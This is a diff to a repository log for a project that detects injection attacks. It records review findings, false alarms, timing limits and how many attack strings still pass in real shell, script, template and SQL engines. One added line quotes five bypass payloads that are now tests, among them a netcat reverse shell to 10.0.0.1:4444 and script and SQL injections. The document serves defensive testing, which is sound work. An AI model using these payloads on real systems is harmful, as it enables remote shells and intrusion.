@@ -7,7 +7,7 @@ Repository-local continuity log for autonomous agents and human operators. Updat
 `v0.3.16` was published after every measurement was green. Two reviewers who had not written the rules then read them and found 18 points, among them false alarms on file names (`2024-document.pdf`) and a scan (since `v0.3.15`) whose time grew with the square of the input (`2016$` repeated: 1.7 s for 64 KiB).
 
 - **Millions of real texts do not show everything.** The collections held no file names, chart legends or templates of chat models. What helped was a generator of harmless texts from the words the detectors themselves know, in about 110 shapes that people write (177,513 texts): `v0.3.15` reports 1,064 of them, `v0.3.16` 3,658, now 2,954. Half of the rest is `5 > 5 and word`, which comes from the generator.
-- **Have new rules read by somebody else before the release, not after it.**
+- **Have new rules read by somebody else before the release, not after it.** The corrections as well: a third review of them, before the tag, found five attacks that they let through (`x;\nc 10.0.0.1 4444 -e /bin/sh`, `1}alert(1);{`, `0 or 1` with `-- -` on the next line, `method('system').call('id')`, `document.children[0].innerHTML=name`). All are tests now.
 - **The test of linear time needs units that no rule expects.** Rows of one to three tokens, repeated to 64 KiB, are a good source; the slowest now takes 22 ms (`\;${`), and all grow in proportion.
 - **All attack lists were tried again** in the real engines after the corrections: shell 301 of 6,494 pass, script 0 of 7,801, templates that take over the server 0 of 166, SQL (SQLite) 1,386 of 38,184.
 
